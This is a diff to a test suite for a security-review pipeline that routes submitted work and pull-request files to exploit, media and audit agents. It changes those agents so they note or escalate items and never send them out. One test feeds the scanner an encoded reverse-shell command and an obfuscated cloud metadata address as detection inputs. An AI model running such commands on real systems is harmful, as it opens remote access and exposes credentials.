@@ -112,12 +112,10 @@ test('SA1: six new components, each with its own role, key, entry point and dail
   const ag = await q(`select component, mode, daily_cap from app.sec_agents order by component`);
   assert.deepStrictEqual(ag.map((a) => a.component + ':' + a.mode), [...AGENTS].sort().map((a) => a + ':on'), 'every agent on at the merge');
   assert.ok(ag.every((a) => a.daily_cap > 0));
-  // No route out of a new component releases or approves: each goes out ("no concern", "clean") or up.
+  // No route out of a new component releases, approves or lets anything out: each goes up, never to egress.
   const out = await q(`select from_component, decision, to_component from app.route_routes where from_component = any (array['${AGENTS.join("','")}'])`);
-  for (const r of out) {
-    assert.ok(['egress', 'cso', 'human', 'second_look'].includes(r.to_component), JSON.stringify(r));
-    if (r.to_component === 'egress') assert.ok(['no concern', 'clean'].includes(r.decision), JSON.stringify(r));
-  }
+  assert.ok(out.length > 0);
+  for (const r of out) assert.ok(['cso', 'human', 'second_look'].includes(r.to_component), JSON.stringify(r));
   const [{ keys }] = await q(`select count(*)::int as keys from app.route_keys`);
   const [{ cs }] = await q(`select count(*)::int as cs from app.route_components`);
   assert.strictEqual(keys, cs);
@@ -180,11 +178,13 @@ test('SA3: the JEVs exploit agent reads what the Wall flags; a known exploit goe
   await reviewers({ er: 'off' });
 });
 
-test('SA4: flagged work with no exploit pattern goes out from the JEVs exploit agent as "no concern"', async () => {
+const noted = async (who, ref) => (await q(`select 1 from app.route_log where kind = 'unrouted' and component = '${who}' and item_ref = '${ref}' and detail ->> 'why' like 'noted:%'`)).length;
+test('SA4: flagged work with no exploit pattern is noted by the JEVs exploit agent, never sent out', async () => {
   const sub = await submission('My notes are at https://bit.ly/plain');
   await secRun();
-  const tr = await traceAll('submission', sub);
-  assert.ok(allHops(tr).includes('jev_exploit>egress:no concern'), JSON.stringify(allHops(tr)));
+  const h = allHops(await traceAll('submission', sub));
+  assert.ok(h.some((x) => x.startsWith('wall>jev_exploit:')) && !h.some((x) => x.startsWith('jev_exploit>')), JSON.stringify(h));
+  assert.strictEqual(await noted('jev_exploit', sub), 1);
 });
 
 test('SA5: media review reads a pull request\'s files: a scripted SVG or a double extension to the CSO, an archive held for Second Look, plain images out', async () => {
@@ -200,14 +200,15 @@ test('SA5: media review reads a pull request\'s files: a scripted SVG or a doubl
   const zip = await prWork(9303, [{ filename: 'assets/bundle.zip', status: 'added' }]);
   const png = await prWork(9304, [{ filename: 'images/logo.png', status: 'added', scan: 'clean' }]);
   await secRun();
-  const exp = { [svg]: 'media_review>cso:security finding', [dbl]: 'media_review>cso:security finding', [zip]: 'media_review>second_look:hold', [png]: 'media_review>egress:no concern' };
+  const exp = { [svg]: 'media_review>cso:security finding', [dbl]: 'media_review>cso:security finding', [zip]: 'media_review>second_look:hold', [png]: null };
   let read = 0;
   for (const [sub, want] of Object.entries(exp)) {
     const h = allHops(await traceAll('pr_files', sub));
     // What the Wall itself refused is already out (and stopped); media review reads everything else.
     if (h.includes('wall>egress:refuse')) { assert.ok(!h.some((x) => x.includes('media_review')), JSON.stringify(h)); continue; }
     assert.ok(h.includes('wall>media_review:review media'), sub + ' ' + JSON.stringify(h));
-    assert.ok(h.includes(want), want + ' ' + JSON.stringify(h));
+    if (want) assert.ok(h.includes(want), want + ' ' + JSON.stringify(h));
+    else assert.ok(!h.some((x) => x.startsWith('media_review>')) && await noted('media_review', sub) === 1, 'noted, not sent: ' + JSON.stringify(h));
     read++;
   }
   assert.ok(read >= 2, 'media review read ' + read);
@@ -252,7 +253,9 @@ test('SA7: the random auditor samples what left by egress, re-reads it under tod
   assert.ok(au.every((x) => x.chosen));
   assert.strictEqual(au.find((x) => x.item_ref === clean).outcome, 'clean');
   assert.strictEqual(au.find((x) => x.item_ref === later).outcome, 'finding');
-  assert.ok(allHops(await traceAll('submission', clean)).includes('random_auditor>egress:clean'));
+  assert.ok(allHops(await traceAll('submission', clean)).includes('edge>random_auditor:audit'));
+  assert.ok(!allHops(await traceAll('submission', clean)).some((x) => x.startsWith('random_auditor>')), 'clean is noted, not sent');
+  assert.strictEqual(await noted('random_auditor', clean), 1);
   assert.ok(allHops(await traceAll('submission', later)).includes('random_auditor>cso:finding'));
   // Drawn once a day per item.
   await secRun();
@@ -334,4 +337,49 @@ test('SA11: the exploit patterns read each known form, and not plain prose about
   assert.ok((await scan('bash -i >& %2fdev%2ftcp%2f1.2.3.4%2f9001')).includes('JX01'));
   assert.ok((await scan('169​.254.169.254')).includes('JX04'));
   assert.deepStrictEqual(await scan('We fixed a security bug in the sign-in page and wrote tests for it.'), []);
+});
+
+test('SA12 (review 1): a Wall-held item\'s notice stays held while the JEVs exploit agent and media review are done with it, until Second Look decides', async () => {
+  await reviewers({ er: 'off' });
+  await q(`alter table app.sl_settings disable row level security; update app.sl_settings set mode = 'shadow'; alter table app.sl_settings enable row level security`);
+  const sub = await submission('Held work https://bit.ly/sa12');
+  const h0 = allHops(await traceAll('submission', sub));
+  assert.ok(h0.some((x) => x.startsWith('wall>second_look:')) && h0.some((x) => x.startsWith('wall>jev_exploit:')), JSON.stringify(h0));
+  const key = 'sa12:' + sub;
+  await su.begin(async (t) => { await t.unsafe('set local role dog_work'); return t`select app.notify(${worker.id}::uuid, 'work_decided', 'Your work', 'Decided', '/tasks', 'submission', ${sub}::uuid, ${key})`; });
+  const released = async () => (await q(`select released_at from app.notices where dedupe_key = '${key}'`))[0].released_at;
+  await secRun();
+  await tick();
+  assert.strictEqual(await noted('jev_exploit', sub), 1, 'the agent is done with it');
+  assert.strictEqual(await released(), null, 'still held: Second Look hasn\'t decided');
+  assert.strictEqual((await q(`select 1 from app.route_passes where item_ref = '${sub}' and receiver = 'egress'`)).length, 0, 'nothing went out');
+  await timer((t) => t`select * from app.sl_item_claim(3)`);
+  const [it] = await q(`select id from app.sl_items where kind = 'submission' and ref = '${sub}'`);
+  await timer((t) => t`select app.sl_item_decide(${it.id}::uuid, 'test/model', 'clear', 'fine')`);
+  await tick();
+  assert.notStrictEqual(await released(), null, 'released once Second Look\'s clear went out');
+});
+
+test('SA13 (review 2): the random auditor counts only chosen items against its cap and takes them in the order of their keyed draws', async () => {
+  await q(`alter table app.sec_agents disable row level security; update app.sec_agents set sample_one_in = 2, daily_cap = 3 where component = 'random_auditor'; alter table app.sec_agents enable row level security`);
+  await q(`delete from app.sec_runs where component = 'random_auditor'`);
+  const subs = [];
+  for (let i = 0; i < 12; i++) subs.push(await submission(''));
+  await tick();
+  const [{ t0 }] = await q(`select clock_timestamp() as t0`);
+  await secRun();
+  // (each submission's task went out too, so it is a candidate as well)
+  const mine = await q(`select item_ref from app.sec_audits where item_ref in ('${subs.join("','")}')`);
+  assert.strictEqual(mine.length, 12, 'every candidate drawn');
+  const rows = await su`select item_ref, draw, chosen from app.sec_audits where created_at >= ${t0}`;
+  const [{ runs }] = await q(`select count(*)::int as runs from app.sec_runs where component = 'random_auditor'`);
+  const under = rows.filter((r) => r.draw < 5000);
+  assert.strictEqual(runs, Math.min(3, under.length), 'only chosen items count against the cap');
+  const read = rows.filter((r) => r.chosen).map((r) => r.draw);
+  const waiting = under.filter((r) => !r.chosen).map((r) => r.draw);
+  assert.strictEqual(read.length, runs);
+  assert.ok(rows.filter((r) => r.draw >= 5000).length > 0 || under.length === rows.length);
+  // The ones read are the lowest draws of those under the rate, whatever their IDs.
+  if (waiting.length) assert.ok(Math.max(...read) < Math.min(...waiting), JSON.stringify({ read, waiting }));
+  await q(`alter table app.sec_agents disable row level security; update app.sec_agents set sample_one_in = 20, daily_cap = 200 where component = 'random_auditor'; alter table app.sec_agents enable row level security`);
 });
